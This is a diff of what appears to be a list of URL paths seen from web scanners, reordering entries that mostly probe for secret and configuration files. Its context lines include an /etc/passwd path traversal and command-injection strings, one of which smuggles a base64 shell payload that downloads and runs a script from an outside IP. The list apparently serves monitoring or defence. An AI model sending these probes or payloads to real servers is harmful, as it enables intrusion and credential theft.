@@ -48,8 +48,8 @@ site/.env
 www/.env
 core/.env
 .env.testing
-test.php
 developmentserver/metadatauploader
+test.php
 api/mcp
 docker-compose.yaml
 prod/.env
@@ -124,10 +124,10 @@ mysql.sql
 new/.env
 secrets.yaml
 app/config/parameters.yml
+debug/default/view?panel=config
 project/.env
 app_dev.php/_profiler/open?file=app/config/parameters.yml
 base/.env
-debug/default/view?panel=config
 demo/.env
 google-services.json
 home/.env
@@ -560,6 +560,7 @@ wp-admin/.env
 wp-config.txt
 wp-content/uploads/
 .boto
+Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
 backend/.git/config
 cgi-bin/.env
 config.inc.php.bak
@@ -606,7 +607,6 @@ wp-config.php.txt
 ..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
 .environment
 .idea/WebServers.xml
-Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
 ansible.cfg
 api
 api/.env.production
@@ -1862,6 +1862,7 @@ manage.php
 management/env
 manifest.json
 manual/.env
+mapi.a1net.online:443
 mcp.yaml
 mcp.yml
 mcp_config.json
@@ -3868,7 +3869,6 @@ manager?action=getlogcat&tag=1&priority=D;cd%24%7BIFS%7D%2Ftmp%3Brm%24%7BIFS%7D-
 manager?action=starttraceroute&addr=||echo$IFS"Y2Qke0lGU30vdG1wO3JtJHtJRlN9LXJmJHtJRlN9d2dldC5zaDt3Z2V0JHtJRlN9aHR0cDovLzY0LjE4OC45MS4xODgvd2dldC5zaDtidXN5Ym94JHtJRlN9d2dldCR7SUZTfWh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7c2gke0lGU313Z2V0LnNoJHtJRlN9Z2FjMjUwMDs="|base64$IFS-d|sh
 manager_dev_ping_t
 manual/style/build.properties
-mapi.a1net.online:443
 market/.env
 market/.env.bak
 market/.env.dev
@@ -5688,6 +5688,7 @@ cgi-bin/userLogin
 cgi-bin/webapi
 challenge?nonce=0ee326a234d2b30c6e24fc6d7f3fbc78
 challenge?nonce=926f4ab286ff7a9835f624936948a7dc
+challenge?nonce=a69dd5f5c971fbe3df5279d502e1a061
 chart/values.yaml
 charts/values.yaml?v=18e6211fa9d09365
 chatbot/.env?v=18e6211f1825c386
